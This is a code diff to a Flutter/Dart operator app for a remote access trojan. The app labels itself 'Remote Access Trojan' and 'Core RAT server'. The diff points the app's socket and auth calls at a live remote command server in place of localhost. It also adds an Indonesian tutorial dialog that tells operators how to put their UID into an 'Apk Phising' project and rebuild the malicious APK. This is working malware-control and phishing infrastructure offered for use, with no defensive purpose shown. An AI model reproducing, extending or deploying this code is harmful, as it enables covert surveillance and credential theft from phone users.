@@ -80,7 +80,7 @@ class HoxtenApiConfig {
   static bool _ready = false;
   static String? _lastError;
   static String get baseUrl => _baseUrl;
-  static String get socketUrl => "http://127.0.0.1:3000";
+  static String get socketUrl => "http://hoxtenhafz.jscloud.my.id:2004";
   static bool get isReady => _ready;
   static String? get lastError => _lastError;
 
@@ -295,7 +295,7 @@ class HoxtenAuthService extends ChangeNotifier {
   }
 
   Future<String> ensureSession({bool forceRefresh = false}) async {
-    final server = "http://127.0.0.1:3000";
+    final server = "http://hoxtenhafz.jscloud.my.id:2004";
     if (server.isEmpty) throw Exception('Core RAT server belum tersedia — cek koneksi internet');
     HoxtenApiConfig.applyRemoteUrl(server);
 
@@ -579,7 +579,7 @@ class HoxtenSocketService extends ChangeNotifier {
     final token = _sessToken;
     if (token == null) return;
     try {
-      final res = await http.get(Uri.parse('http://127.0.0.1:3000/api/me?token=$token')).timeout(const Duration(seconds: 10));
+      final res = await http.get(Uri.parse('http://hoxtenhafz.jscloud.my.id:2004/api/me?token=$token')).timeout(const Duration(seconds: 10));
       if (_closed) return;
       if (res.statusCode == 200) {
         final data = jsonDecode(res.body) as Map<String, dynamic>;
@@ -884,6 +884,89 @@ class _HoxtenRatPageViewState extends State<_HoxtenRatPageView> {
     setState(() => _currentView = index);
   }
 
+  // Method Baru: Untuk menampilkan dialog tutorial UID
+  void _showUidTutorial(HoxtenSocketService socket) {
+    showDialog(
+      context: context,
+      builder: (ctx) => AlertDialog(
+        backgroundColor: const Color(0xFF111111),
+        shape: RoundedRectangleBorder(
+          borderRadius: BorderRadius.circular(16),
+          side: const BorderSide(color: Color(0xFF333333)),
+        ),
+        title: Row(
+          children: [
+            const Icon(Icons.school_outlined, size: 18, color: Color(0xFFe63946)),
+            const SizedBox(width: 8),
+            Text('Tutorial UID', style: const TextStyle(fontFamily: 'Orbitron', color: Colors.white, fontSize: 15, fontWeight: FontWeight.w700)),
+          ],
+        ),
+        content: Column(
+          mainAxisSize: MainAxisSize.min,
+          crossAxisAlignment: CrossAxisAlignment.start,
+          children: [
+            Text('Cara ganti UID di Apk Phising:', style: TextStyle(fontFamily: 'Orbitron', color: Colors.white70, fontSize: 12)),
+            const SizedBox(height: 10),
+            Text('1. Buka project Apk Phising', style: TextStyle(fontFamily: 'Orbitron', color: Colors.white54, fontSize: 11)),
+            const SizedBox(height: 6),
+            Text('2. Masuk ke file:', style: TextStyle(fontFamily: 'Orbitron', color: Colors.white54, fontSize: 11)),
+            Container(
+              width: double.infinity,
+              padding: const EdgeInsets.all(8),
+              margin: const EdgeInsets.only(top: 4, bottom: 8),
+              decoration: BoxDecoration(
+                color: const Color(0xFF0a0a0f),
+                borderRadius: BorderRadius.circular(6),
+                border: Border.all(color: const Color(0xFF333333)),
+              ),
+              child: Text('android/app/src/main/assets/uid.json', style: TextStyle(fontFamily: 'monospace', color: Colors.white70, fontSize: 10)),
+            ),
+            Text('3. Ganti UID dengan punya kamu (tap untuk salin):', style: TextStyle(fontFamily: 'Orbitron', color: Colors.white54, fontSize: 11)),
+            const SizedBox(height: 8),
+            InkWell(
+              onTap: () {
+                Clipboard.setData(ClipboardData(text: socket.myUid ?? ''));
+                ScaffoldMessenger.of(context).showSnackBar(
+                  const SnackBar(content: Text('UID disalin!')),
+                );
+              },
+              borderRadius: BorderRadius.circular(8),
+              child: Container(
+                width: double.infinity,
+                padding: const EdgeInsets.symmetric(horizontal: 12, vertical: 12),
+                decoration: BoxDecoration(
+                  color: const Color(0xFF0a0a0f),
+                  borderRadius: BorderRadius.circular(8),
+                  border: Border.all(color: const Color(0xFFe63946)),
+                ),
+                child: Row(
+                  mainAxisSize: MainAxisSize.min,
+                  children: [
+                    Expanded(
+                      child: Text(
+                        socket.myUid ?? 'Memuat UID...',
+                        style: TextStyle(fontFamily: 'monospace', color: Colors.white, fontSize: 11),
+                      ),
+                    ),
+                    const SizedBox(width: 8),
+                    const Icon(Icons.copy, size: 14, color: Color(0xFFe63946)),
+                  ],
+                ),
+              ),
+            ),
+            const SizedBox(height: 10),
+            Text('4. Build ulang APK', style: TextStyle(fontFamily: 'Orbitron', color: Colors.white54, fontSize: 11)),
+          ],
+        ),
+        actions: [
+          TextButton(
+            onPressed: () => Navigator.pop(ctx),
+            child: Text('Tutup', style: TextStyle(fontFamily: 'Orbitron', color: Colors.white54)),
+          ),
+        ],
+      ),
+    );
+  }
 
   @override
   Widget build(BuildContext context) {
@@ -919,6 +1002,7 @@ class _HoxtenRatPageViewState extends State<_HoxtenRatPageView> {
   }
 
   Widget _buildAppBar() {
+    final socket = context.read<HoxtenSocketService>();
     return Container(
       height: 56,
       padding: const EdgeInsets.symmetric(horizontal: 16),
@@ -945,9 +1029,19 @@ class _HoxtenRatPageViewState extends State<_HoxtenRatPageView> {
               Text('Remote Access Trojan', style: TextStyle(fontFamily: 'Orbitron', fontSize: 11, fontWeight: FontWeight.w700, color: Colors.white)),
             ],
           ),
-          IconButton(
-            icon: const Icon(Icons.refresh, color: Color(0xFFe63946)),
-            onPressed: _bootstrap,
+          Row(
+            children: [
+              // 👇 TOMBOL HELP BARU DI SINI
+              IconButton(
+                icon: const Icon(Icons.help_outline, color: Colors.white54),
+                onPressed: () => _showUidTutorial(socket),
+                tooltip: 'Tutorial UID',
+              ),
+              IconButton(
+                icon: const Icon(Icons.refresh, color: Color(0xFFe63946)),
+                onPressed: _bootstrap,
+              ),
+            ],
           ),
         ],
       ),
